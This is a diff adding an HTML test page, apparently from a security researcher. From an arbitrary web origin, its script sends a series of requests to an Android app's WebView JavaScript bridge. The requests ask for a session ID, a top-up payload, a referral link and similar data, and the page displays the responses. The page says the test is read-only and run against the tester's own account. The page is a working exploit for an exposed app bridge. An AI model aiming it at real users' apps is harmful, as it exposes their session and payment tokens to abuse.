@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>Bridge dump v5 — read-only actions (own account)</title>
+</head>
+<body style="font-family:monospace;background:#111;color:#0f0;padding:12px;white-space:pre-wrap;word-break:break-all">
+<h3 style="color:#0f0">SECURITY TEST v5 — read-only actions desde origin arbitrario (own account)</h3>
+<div id="log">Waiting 3s...</div>
+<script>
+function log(s){ document.getElementById('log').textContent += "\n" + s; }
+window.callWebView = function(o){
+  try { log("CALLBACK >>> " + (typeof o === "string" ? o : JSON.stringify(o))); }
+  catch(e){ log("CALLBACK raw: " + o); }
+};
+// SOLO read-only: sin logout_with_message, sin request_top_up, sin request_post_loyalty_screen
+var actions = [
+  {action:"get_shield_session_id", data:{}},
+  {action:"get_topup_payload", data:{}},
+  {action:"get_marketing_referral_link", data:{}},
+  {action:"get_acdc", data:{}},
+  {action:"request_get_loyalty_screen", data:{}}
+];
+setTimeout(function(){
+  actions.forEach(function(a,i){
+    setTimeout(function(){
+      log("SENT <<< " + JSON.stringify(a));
+      try { window.Android.postMessage(JSON.stringify(a)); }
+      catch(e){ log("ERR: " + e); }
+    }, 4000*(i+1));
+  });
+  setTimeout(function(){ log("\n--- DUMP COMPLETE ---"); }, 4000*(actions.length+1));
+}, 3000);
+</script>
+</body>
+</html>
